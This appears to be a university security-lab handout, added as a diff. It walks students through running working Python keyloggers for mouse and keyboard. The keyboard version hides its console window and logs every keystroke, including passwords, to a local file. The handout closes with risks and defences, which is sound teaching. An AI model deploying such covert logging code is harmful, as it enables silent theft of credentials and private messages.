@@ -1,0 +1,162 @@
+========================================================
+  M.Sc (I.T) Sem-II | Security Assessment Architecture
+  Practical No. 6
+  AIM: Execute Keylogger Script and Observe the Risks Associated with Keyloggers
+========================================================
+
+ABOUT THIS PRACTICAL:
+A keylogger is a type of surveillance software (or hardware) that records
+every keystroke made on a keyboard and mouse — including passwords, messages,
+and sensitive data — and logs them to a file, often without the user's
+knowledge. This practical demonstrates how keyloggers work using Python,
+and highlights the serious security risks they pose.
+
+WARNING: Running keyloggers on systems without explicit authorization is
+illegal and unethical. This is for educational/security awareness purposes only.
+
+--------------------------------------------------------
+PREREQUISITES:
+  - Python 3 installed on a Windows machine.
+  - Administrator/elevated privileges.
+  - Libraries: pynput, pywin32 (for keyboard listener part).
+  - A folder at D:\Keylogger\ must exist before running.
+--------------------------------------------------------
+
+STEP 1: Create the Keylogger Folder on D Drive
+  - Open File Explorer.
+  - Navigate to the D: drive.
+  - Right-click in an empty area of the D: drive folder.
+  - Select "New" > "Folder".
+  - Name the folder exactly:
+      Keylogger
+  - The full path should be: D:\Keylogger\
+  - This is where the log files will be saved by the keylogger scripts.
+
+--------------------------------------------------------
+PART A: MOUSE KEYLOGGER (Tracks mouse clicks, movements, scrolls)
+--------------------------------------------------------
+
+STEP 2: Write the Mouse Keylogger Code
+  - Open any Python IDE (e.g., VS Code, IDLE, or Notepad).
+  - Create a new file named: mouse_keylogger.py
+  - Type or paste the following code:
+
+------ CODE START ------
+
+print("\tSecurity Assessment, Architecture and Design")
+print("\tPractical No. 6 - Keylogger (on Mouse)")
+
+from pynput import mouse
+
+log_file = "D:/Keylogger/log_mouse.txt"
+
+# Function to write mouse events to file
+def write_to_file(event):
+    with open(log_file, "a") as file:
+        file.write(event + "\n")
+
+# Function for mouse click events
+def on_click(x, y, button, pressed):
+    if pressed:
+        write_to_file(f"Mouse Clicked at ({x}, {y}) with {button}")
+
+# Function for mouse movement events
+def on_move(x, y):
+    write_to_file(f"Mouse Moved to ({x}, {y})")
+
+# Function for mouse scroll events
+def on_scroll(x, y, dx, dy):
+    write_to_file(f"Mouse Scrolled at ({x}, {y}) with delta ({dx}, {dy})")
+
+# Setting up listener
+with mouse.Listener(on_click=on_click, on_move=on_move, on_scroll=on_scroll) as listener:
+    listener.join()
+
+------ CODE END ------
+
+STEP 3: Install the Required Library for Mouse Keylogger
+  - Open CMD (Command Prompt).
+  - Run the following command:
+      pip install pynput
+  - Wait for installation to complete.
+
+STEP 4: Run the Mouse Keylogger
+  - In CMD, navigate to the folder where you saved mouse_keylogger.py.
+  - Run:
+      python mouse_keylogger.py
+  - The script starts silently listening for mouse events.
+  - Move your mouse, click, and scroll on the screen.
+  - Open D:\Keylogger\log_mouse.txt to see the logged mouse activity.
+
+--------------------------------------------------------
+PART B: KEYBOARD KEYLOGGER (Tracks every keypress including special keys)
+--------------------------------------------------------
+
+STEP 5: Write the Keyboard Keylogger Code (Hidden Console Window)
+  - Create a new file named: keyboard_keylogger.py
+  - Type or paste the following code:
+
+------ CODE START ------
+
+import win32api
+import win32console
+import win32gui
+import pythoncom
+from pynput import keyboard
+
+# Hide the console window so the keylogger runs silently in background
+win = win32console.GetConsoleWindow()
+win32gui.ShowWindow(win, 0)
+
+def on_press(key):
+    try:
+        keylogs = key.char   # Regular character keys (a, b, c, 1, 2...)
+    except AttributeError:
+        if key == keyboard.Key.enter:
+            keylogs = '\n'   # Log Enter key as a new line
+        else:
+            keylogs = str(key)   # Log special keys (Key.shift, Key.ctrl, etc.)
+    
+    with open(r'D:\Keylogger\keylogger_log.txt', 'a') as f:
+        f.write(keylogs)
+
+# Start listening to all keyboard events
+listener = keyboard.Listener(on_press=on_press)
+listener.start()
+
+pythoncom.PumpMessages()   # Keeps the script running indefinitely
+
+------ CODE END ------
+
+STEP 6: Install Required Libraries for Keyboard Keylogger
+  - Open CMD and run the following commands one by one:
+      pip install pynput
+      pip install pywin32
+  - Wait for each installation to complete.
+
+STEP 7: Run the Keyboard Keylogger
+  - In CMD, navigate to the location of keyboard_keylogger.py.
+  - Run:
+      python keyboard_keylogger.py
+  - The console window will disappear (hidden by win32gui.ShowWindow).
+  - The keylogger is now running silently in the background.
+  - Open any text editor and type some text including passwords.
+  - Open D:\Keylogger\keylogger_log.txt to see all keystrokes recorded.
+
+STEP 8: Stop the Keylogger
+  - Open Task Manager (Ctrl + Shift + Esc).
+  - Find the Python process in the list.
+  - Select it and click "End Task".
+
+--------------------------------------------------------
+KEY SECURITY RISKS OBSERVED:
+  - Keyloggers can silently capture passwords, credit card numbers, messages.
+  - The hidden console trick makes them nearly invisible to regular users.
+  - Log files can be sent to an attacker remotely via email or FTP.
+  - Defense measures:
+      * Use a trusted Antivirus/Anti-malware that detects keyloggers.
+      * Use Virtual Keyboards for entering sensitive information.
+      * Monitor running processes and startup programs regularly.
+      * Keep your OS and security software updated.
+      * Never install software from unknown/untrusted sources.
+========================================================
